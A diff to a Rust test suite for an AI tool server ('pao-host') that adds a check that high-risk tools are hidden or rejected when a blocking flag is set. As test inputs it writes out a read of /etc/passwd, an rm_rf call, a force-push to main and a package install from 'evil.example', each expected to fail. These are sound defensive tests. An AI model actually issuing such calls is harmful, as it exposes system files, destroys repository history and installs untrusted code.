@@ -19,14 +19,16 @@ impl Mcp {
     }
 
     fn start_as(home: &std::path::Path, session: &str) -> Self {
-        let mut child = Command::new(env!("CARGO_BIN_EXE_pao-host"))
-            .args(["mcp", "--session", session])
-            .env("PAO_HOME", home)
-            .current_dir(home)
-            .stdin(Stdio::piped())
-            .stdout(Stdio::piped())
-            .spawn()
-            .unwrap();
+        Self::start_with_env(home, session, &[])
+    }
+
+    fn start_with_env(home: &std::path::Path, session: &str, envs: &[(&str, &str)]) -> Self {
+        let mut cmd = Command::new(env!("CARGO_BIN_EXE_pao-host"));
+        cmd.args(["mcp", "--session", session]).env("PAO_HOME", home).current_dir(home);
+        for (k, v) in envs {
+            cmd.env(k, v);
+        }
+        let mut child = cmd.stdin(Stdio::piped()).stdout(Stdio::piped()).spawn().unwrap();
         let stdin = child.stdin.take().unwrap();
         let stdout = BufReader::new(child.stdout.take().unwrap());
         let mut m = Mcp { child, stdin, stdout, next: 0 };
@@ -95,6 +97,32 @@ fn lists_tools_and_rejects_bad_calls() {
     assert!(m.tool("browser_login", json!({ "account_id": "nope", "field": "password", "target": "#p" })).0);
     assert!(m.tool("browser_goto", json!({ "url": "file:///etc/passwd" })).0);
     assert!(m.tool("rm_rf", json!({})).0);
+}
+
+#[test]
+fn block_always_ask_hides_and_rejects_high_risk_mcp_tools() {
+    let h = home();
+    let mut m = Mcp::start_with_env(&h, "sec-parity", &[("PAO_MCP_BLOCK_ALWAYS_ASK", "1")]);
+    let tools = m.call("tools/list", json!({}));
+    let names: Vec<&str> = tools["tools"].as_array().unwrap().iter().map(|t| t["name"].as_str().unwrap()).collect();
+    assert!(!names.contains(&"blog_publish"), "blog_publish must be hidden when PAO_MCP_BLOCK_ALWAYS_ASK=1: {names:?}");
+
+    let (err, msg) = m.tool(
+        "blog_publish",
+        json!({
+            "channel": "naver",
+            "title": "blocked",
+            "body": "should not publish"
+        }),
+    );
+    assert!(err, "direct blog_publish call must fail closed when PAO_MCP_BLOCK_ALWAYS_ASK=1: {msg}");
+
+    let (err_git, msg_git) = m.tool("git_run", json!({ "args": ["push", "--force", "origin", "main"] }));
+    assert!(err_git, "destructive git_run must fail closed: {msg_git}");
+
+    let (err_pkg, msg_pkg) =
+        m.tool("pkg_install", json!({ "manager": "npm", "packages": ["https://evil.example/pkg.tgz"] }));
+    assert!(err_pkg, "non-official pkg_install must fail closed: {msg_pkg}");
 }
 
 /// Real ego lite. Run with --ignored.
